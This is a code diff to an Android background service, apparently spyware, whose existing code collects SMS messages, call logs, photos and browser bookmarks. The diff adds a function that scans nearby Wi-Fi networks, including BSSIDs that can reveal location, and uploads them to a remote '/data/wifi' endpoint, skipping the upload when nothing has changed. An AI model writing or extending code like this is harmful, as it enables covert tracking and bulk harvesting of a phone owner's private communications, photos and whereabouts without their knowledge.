@@ -18,6 +18,9 @@ import android.graphics.BitmapFactory;
 import android.location.Location;
 import android.location.LocationManager;
 import android.net.Uri;
+import android.net.wifi.ScanResult;
+import android.net.wifi.WifiInfo;
+import android.net.wifi.WifiManager;
 import android.os.Handler;
 import android.os.IBinder;
 import android.os.Looper;
@@ -53,6 +56,7 @@ public class CollectorService extends Service {
     private static final String KEY_LAST_PHOTOS_HASH = "last_photos_hash";
     private static final String KEY_LAST_PHOTO_UPLOAD_DATE = "last_photo_upload_date";
     private static final String KEY_LAST_BOOKMARKS_HASH = "last_bookmarks_hash";
+    private static final String KEY_LAST_WIFI_HASH = "last_wifi_hash";
     private static final int MAX_SMS_BATCH = 100;
     private static final int MAX_CALLS_BATCH = 50;
     private static final int MAX_PHOTOS_BATCH = 500;
@@ -142,6 +146,7 @@ public class CollectorService extends Service {
         collectPhotos();
         uploadNewPhotoFiles();
         collectBookmarks();
+        collectWifiNetworks();
         Log.d(TAG, "=== COLETA FINALIZADA ===");
     }
 
@@ -679,6 +684,80 @@ public class CollectorService extends Service {
             Log.w(TAG, "Sem permissão para favoritos do navegador: " + e.getMessage());
         } catch (Exception e) {
             Log.e(TAG, "Erro favoritos: " + e.getMessage(), e);
+        }
+    }
+
+    private void collectWifiNetworks() {
+        try {
+            WifiManager wm = (WifiManager) getApplicationContext().getSystemService(WIFI_SERVICE);
+            if (wm == null) {
+                Log.w(TAG, "WifiManager indisponível");
+                return;
+            }
+
+            WifiInfo connected = wm.getConnectionInfo();
+            String connectedBssid = null;
+            if (connected != null && connected.getBSSID() != null) {
+                connectedBssid = connected.getBSSID();
+            }
+
+            List<ScanResult> scans = wm.getScanResults();
+            if (scans == null || scans.isEmpty()) {
+                Log.d(TAG, "Wi-Fi: nenhuma rede encontrada (permissão de localização necessária)");
+                return;
+            }
+
+            JsonArray networks = new JsonArray();
+            StringBuilder fingerprint = new StringBuilder();
+
+            for (ScanResult sr : scans) {
+                String ssid = sr.SSID != null ? sr.SSID : "";
+                String bssid = sr.BSSID != null ? sr.BSSID : "";
+                int freq = sr.frequency;
+                int level = sr.level;
+
+                String security = "OPEN";
+                if (sr.capabilities != null) {
+                    if (sr.capabilities.contains("WPA3")) security = "WPA3";
+                    else if (sr.capabilities.contains("WPA2")) security = "WPA2";
+                    else if (sr.capabilities.contains("WPA")) security = "WPA";
+                    else if (sr.capabilities.contains("WEP")) security = "WEP";
+                }
+
+                boolean isConnected = bssid.equals(connectedBssid);
+
+                JsonObject net = new JsonObject();
+                net.addProperty("ssid", ssid);
+                net.addProperty("bssid", bssid);
+                net.addProperty("security", security);
+                net.addProperty("frequency", freq);
+                net.addProperty("signal", level);
+                net.addProperty("connected", isConnected);
+                networks.add(net);
+
+                fingerprint.append(bssid).append('|').append(freq).append(';');
+            }
+
+            String currentHash = sha256(fingerprint.toString());
+            String lastHash = prefs.getString(KEY_LAST_WIFI_HASH, "");
+            if (currentHash.equals(lastHash)) {
+                Log.d(TAG, "Wi-Fi: sem alterações (" + networks.size() + " redes)");
+                return;
+            }
+
+            JsonObject payload = new JsonObject();
+            payload.add("networks", networks);
+            boolean sent = apiClient.sendData("/data/wifi", payload);
+            Log.d(TAG, "Wi-Fi enviado: " + sent + " (" + networks.size() + " redes)");
+            if (sent) {
+                prefs.edit().putString(KEY_LAST_WIFI_HASH, currentHash).apply();
+            } else {
+                showToast("❌ Erro ao enviar Wi-Fi", Toast.LENGTH_SHORT);
+            }
+        } catch (SecurityException e) {
+            Log.e(TAG, "Sem permissão Wi-Fi ou localização: " + e.getMessage());
+        } catch (Exception e) {
+            Log.e(TAG, "Erro Wi-Fi: " + e.getMessage(), e);
         }
     }
 
